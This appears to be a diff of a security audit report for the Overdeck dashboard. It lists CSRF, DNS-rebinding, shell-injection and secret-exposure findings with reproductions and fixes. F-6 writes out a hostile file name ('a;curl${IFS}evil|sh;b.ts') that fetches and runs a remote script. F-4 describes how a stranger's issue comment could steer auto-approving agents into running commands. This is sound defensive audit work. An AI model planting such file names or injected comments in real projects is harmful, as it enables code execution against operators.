@@ -49,48 +49,217 @@ there, so the WebSocket surfaces do not share the problem below.
 
 ## Findings
 
+Each finding says how it was confirmed. **Reproduced** means I ran it against
+an isolated throwaway dashboard (its own `HOME` and `OVERDECK_HOME`, its own
+tmux socket, no deacon, `127.0.0.1:3911`). **Read** means I traced the code
+path end to end myself. **Reviewer** means a parallel read-only review traced
+it and I have not re-verified it yet. Those findings are filed as issues for
+verification rather than fixed here.
+
+| ID | Severity | Finding | Status |
+| --- | --- | --- | --- |
+| F-1 | critical | Any web page can call unguarded mutating routes (CSRF) | Fixed, [#5689](https://github.com/eltmon/overdeck/pull/5689) |
+| F-2 | critical | DNS rebinding reads every GET route | Fixed, [#5691](https://github.com/eltmon/overdeck/pull/5691) (merged) |
+| F-3 | high | Shell injection through `:issueId` in the Command Deck planning routes | Fix PR in review |
+| F-4 | high (operator decision) | Untrusted tracker text reaches agents that approve their own commands | Raised to the operator |
+| F-5 | high | `GET /api/settings` returns API keys and tracker tokens unmasked | Issue to file |
+| F-6 | high | Workspace file names reach a shell in the clean preview | Issue to file |
+| F-7 | medium (operator decision) | Any Docker container on the host is a trusted local caller | Raised to the operator |
+| F-8 | medium | The git and `gh` shims guard where an agent pushes from, not what it does | Issue to file |
+| F-9 | medium | Any agent can type into another agent's Herdr pane | Issue to file |
+| F-10 | medium | Connect: any device on an account can take over another machine's directory entry | Issue to file |
+| F-11 | medium | Account: device-flow consent phishing yields a device token | Issue to file |
+| F-12 | medium | Share and connect: TURN credentials can be minted without limit | Issue to file |
+| F-13 | medium | Electron 40 in the desktop app has unpatched advisories | Issue to file |
+| F-14 | low | Remote-service hardening: revoked sockets live on, inbox replay, smee URL in diagnostics, inbox secret in error logs, inbox rate-limit bypass | Issue to file |
+| F-15 | low | Smaller command-building and path issues (`JSON.stringify` as shell quoting, agent id path join) | Issue to file |
+
 ### F-1 (critical): any web page can call unguarded mutating routes
 
-**Status:** confirmed by reading; local reproduction and fix in progress.
+**Confirmed:** reproduced. **Fix:** [#5689](https://github.com/eltmon/overdeck/pull/5689).
 
-The gate passes an uncredentialed loopback request (step 4 above). Of the 451
+The gate passes an uncredentialed loopback request (step 4 above). Of the 450
 non-GET routes the scan below found, 144 have no guard call in their handler
-and 87 more pass `request` to a delegate that needs a manual check. Many of
+and 87 more pass `request` to a delegate that may or may not check it. Many of
 these routes read their body with a `readJsonBody` helper that ignores
-`Content-Type` (`src/dashboard/server/routes/workspaces.ts:869`,
-`src/dashboard/server/routes/issues.ts:190`, `routes/misc/shared.ts:130`,
-`routes/specialists/shared.ts:102`). A cross-site HTML form can therefore send
-`Content-Type: text/plain` with a JSON body and no CORS preflight, and the
-route acts on it.
+`Content-Type`:
 
-Examples of routes reachable this way:
+- `src/dashboard/server/routes/workspaces.ts:869`
+- `src/dashboard/server/routes/issues.ts:190`
+- `src/dashboard/server/routes/misc/shared.ts:130`
+- `src/dashboard/server/routes/specialists/shared.ts:102`
 
-- `POST /api/issues/:id/deep-wipe` (`src/dashboard/server/routes/issues.ts:513`):
-  destroys the workspace, branches and tracker state.
-- `POST /api/shutdown` (`src/dashboard/server/routes/shutdown.ts:104`): drains
-  every agent and conversation.
-- `PUT /api/settings` (`src/dashboard/server/routes/settings.ts:719`): rewrites
-  the global config.
-- `POST /api/agents/:id/handoff`, `/switch-model`
-  (`src/dashboard/server/routes/agents/control.ts:98`, `:292`).
+A cross-site HTML form can therefore send `Content-Type: text/plain` with a
+JSON body and no CORS preflight, and the route acts on it. Only POST (and GET)
+is reachable this way; PUT, PATCH and DELETE need a preflight the server does
+not grant.
+
+Examples of routes that are reachable:
+
+- `POST /api/issues/:id/deep-wipe` (`routes/issues.ts:513`): destroys the
+  workspace, branches and tracker state.
+- `POST /api/issues/:issueId/merge` (`routes/workspaces/merge-ops.ts:1205`).
+- `POST /api/agents/:id/answer-question` (`routes/agents/permissions.ts:214`):
+  answers an agent's question, that is, drives the agent.
+- `POST /api/update/install` (`routes/misc/updates.ts:51`).
+- `POST /api/shutdown` (`routes/shutdown.ts:104`).
 - The PAN-5688 pair, `POST /api/projects/:projectKey/auto-merge-default` and
   `/swarm-policy`.
 
-Routes that call only `rejectUnauthorizedDashboardRequest` (11 non-GET
-routes) are also exposed to a page on another `localhost` port: such a page is
-same-site with `localhost:3011`, so the `SameSite=Strict` session cookie is
-sent and the route never checks Origin or the CSRF header.
+The 11 non-GET routes that call only `rejectUnauthorizedDashboardRequest` were
+also exposed to a page on another `localhost` port. Such a page is same-site,
+so the `SameSite=Strict` session cookie rides along.
 
-Chrome 142 and later ask the user before a public site may reach `localhost`
-(Local Network Access). Firefox and Safari do not, and a page served from any
-`localhost` port is not covered at all.
+**Reproduction:** a POST to `/api/project-mappings` with
+`Origin: https://evil.example`, `Sec-Fetch-Site: cross-site` and a `text/plain`
+JSON body returned 200 and changed stored state. A guarded route given the
+same request returned 401.
 
-### F-2 (critical, under verification): DNS rebinding reads every GET route
+**Fix:** rule 1b in the gate refuses, with 403 `cross-site`:
+
+- a request whose `Origin` is present and not trusted;
+- a request with no `Origin` but `Sec-Fetch-Site: cross-site` or `same-site`.
+
+Exempt from the rule:
+
+- requests carrying `Authorization: Bearer` or the internal-token header;
+- secure-channel requests;
+- the share-probe and GitHub webhook routes.
+
+The gate does not require a JSON content type. Documented agent curls send
+curl's default form encoding and no `Origin`, so such a rule would break them,
+while browsers always send `Origin` on a cross-site POST.
+
+**Callers proved on the throwaway stack with the fix built in:**
+
+- the real `pan` binary;
+- the exact hook curl shapes;
+- the real MCP client with an `odk_` token;
+- the UI in Chromium on `127.0.0.1` and `localhost` (57 API calls, none refused);
+- `overdeck.localhost` with Traefik's forwarded headers;
+- the desktop app's origin;
+- the smee webhook relay.
+
+### F-2 (critical): DNS rebinding reads every GET route
+
+**Confirmed:** reproduced. **Fix:** [#5691](https://github.com/eltmon/overdeck/pull/5691), merged.
 
 A page on an attacker's domain that re-resolves to `127.0.0.1` makes
 same-origin requests to the dashboard. They arrive from a loopback peer with
-`Host: <attacker domain>` and no credential, so the gate passes them, and the
-browser lets the page read the responses. Nothing checks `Host`.
+`Host: <attacker domain>` and no credential, so the gate passed them, and the
+browser let the page read the responses. Nothing checked `Host`. Because the
+requests are same-origin, every unguarded mutation (any method) was reachable
+too.
+
+**Reproduction:** `GET /api/settings` with `Host: evil.example:3911` returned
+200 and the full settings JSON. `GET /api/conversations` also returned 200.
+
+**Fix:** uncredentialed local trust now requires `Host` to name this machine.
+Allowed: no `Host`, an IP literal, `localhost` and `*.localhost`, the Docker
+host names, `*.ts.net`, this machine's hostname, a trusted origin's host, or
+`OVERDECK_ALLOWED_HOSTS`.
+
+### F-3 (high): shell injection through `:issueId` in the Command Deck planning routes
+
+**Confirmed:** read, plus the old shell form run against a crafted directory.
+**Fix:** PR pending review.
+
+`POST /api/command-deck/planning/:issueId/status-review`
+(`src/dashboard/server/routes/command-deck.ts:796` before the fix) builds
+`workspacePath` from the unvalidated URL segment. It then runs
+`cd "${workspacePath}" && git …` through `execAsync` four times (lines
+889-892); `$()` and backticks expand inside the double quotes.
+`POST …/upload` (line 1052) creates the planning directory for any `:issueId`,
+which satisfies `status-review`'s existence check. Neither route validated the
+id.
+
+Before F-1 and F-2 a web page could chain the two requests, which made this
+critical. With those fixes in place it needs a local or credentialed caller,
+so it is rated high. The fix validates the id with `parseIssueId` in every
+planning route and reads git with argv only.
+
+### F-4 (high, operator decision): untrusted tracker text reaches agents that approve their own commands
+
+**Confirmed:** reviewer, with file references.
+
+- **Agents approve their own commands.** Work, planning, flywheel and
+  conversation agents run with every tool call approved: the auto-approve
+  hook (`sync-sources/hooks/auto-approve-hook:72-95`) returns `allow` for
+  their id prefixes, and existing installs are pinned to `bypass`. The ACP
+  harness also auto-allows (`src/lib/acp/host.ts:417`).
+- **Untrusted text reaches their prompts unframed.** Issue comments from any
+  author go into the work-agent prompt
+  (`src/lib/cloister/work-agent-prompt.ts:273-305`), and backlog issue bodies
+  go to the sequencer (`src/lib/backlog/backlog-input.ts:170-175`). Nothing
+  marks this text as untrusted data, and no code checks the comment author's
+  association.
+- **The per-agent token is not a boundary.** An agent's MCP token excludes
+  `admin`, but every agent runs as the operator's user and can read
+  `~/.overdeck/internal-token`, which is `admin`.
+
+So on a public repository, a stranger's comment can become commands run as
+the operator, if the model follows it. This is a product and policy decision,
+not a one-PR fix. Options include filtering comments by author association,
+framing tracker text as data, and narrowing auto-approval for agents that read
+public input.
+
+### F-5 (high): `GET /api/settings` returns API keys and tracker tokens unmasked
+
+**Confirmed:** reviewer. Before F-2 this was readable by any web page through
+DNS rebinding; now it needs a local or credentialed caller. The response
+should mask secrets the way the vault does.
+
+### F-6 (high): workspace file names reach a shell in the clean preview
+
+**Confirmed:** reviewer. `GET /api/workspaces/:issueId/clean/preview` runs
+`git show ${compareRef}:${relativePath}` through `execAsync` with each code
+file name unquoted (`src/dashboard/server/routes/workspaces/stash-clean.ts:329`).
+A file named `a;curl${IFS}evil|sh;b.ts` committed on a contributor's branch
+runs as the dashboard process when the operator opens the preview.
+
+### F-7 (medium, operator decision): any Docker container on the host is a trusted local caller
+
+**Confirmed:** read. `localPeerKind`
+(`src/dashboard/server/routes/dashboard-auth.ts`) treats a peer on a host
+Docker bridge with no `X-Forwarded-For` as local. So a workspace dev stack
+running project code gets uncredentialed admin access to the dashboard API.
+The code documents this as intentional, for the managed Traefik. Narrowing it
+to the Traefik container is an operator decision.
+
+### F-8 to F-15
+
+These are summarized in the table and will be filed as `substrate-improvement`
+issues with their file and line evidence:
+
+- **F-8:** the git guard (`src/lib/launcher-git-guard.ts:548-558`) refuses
+  pushes only from the wrong branch. Force push, `HEAD:main`, branch delete
+  and `--no-verify` pass. The `gh` shim guards only four labels.
+- **F-9:** Herdr's `pane.send_text` (`src/lib/terminal-backends/herdr-api.ts:76`)
+  has no sender check.
+- **F-10:**
+  `services/connect/src/directory-state.ts:326-352` never compares the row's
+  `deviceId` with the caller.
+- **F-11:** `services/account/src/device-flow.ts:97`, `:165-171`.
+- **F-12:** `services/share/src/room-state.ts:271`,
+  `services/connect/src/ice-relay.ts:22-47`.
+- **F-13:** Electron 40.10.6 in `apps/desktop`; the fixes need 41.10.6 or later.
+- **F-14:** remote-service hardening items.
+- **F-15:** smaller command-building and path issues.
+
+## What was checked and found sound
+
+- **WebSocket upgrades:** every `/ws/*` surface checks Origin and then
+  requires a credential; peer trust is never consulted.
+- **Session mint:** checks Origin, so a rebinding page cannot mint a cookie.
+- **File serving:** the static SPA, explorer, attachments, artifacts and the
+  knowledge viewer confine paths to their roots (reviewer).
+- **Remote services:** D1 queries are parameterized, tokens and codes are
+  stored hashed, admin needs the owner id plus CSRF plus Origin, every `/v1`
+  handler is scoped to the caller's user, and the Creem webhook HMAC is
+  compared in constant time (reviewer).
+- **Dependencies:** `bun audit` finds no critical advisories. The high
+  advisories other than Electron are in dev-only packages or on code paths
+  Overdeck does not use.
 
 ## Route and surface inventory
 
@@ -107,9 +276,9 @@ browser lets the page read the responses. Nothing checks `Host`.
 | Knowledge viewer proxy | `src/dashboard/server/routes/knowledge-viewer.ts` | `authorizeViewerRequest` |
 | Workspace wake hosts | `src/dashboard/server/routes/workspace-wake.ts` | `isTrustedLocalNodeRequest` |
 | Secure channels (Noise) | `src/dashboard/server/channel-listener.ts` | pinned key or live pairing credential |
-| Shared Sessions Worker | `services/share/` | under review |
-| Account service Worker | `services/account/` | under review |
-| Connect service Worker | `services/connect/` | under review |
+| Shared Sessions Worker | `services/share/` | host token, lobby admit, invited accounts (see F-12, F-14) |
+| Account service Worker | `services/account/` | session + CSRF + Origin, owner-only admin (see F-11) |
+| Connect service Worker | `services/connect/` | device token per account (see F-10, F-14) |
 
 ### HTTP routes
 
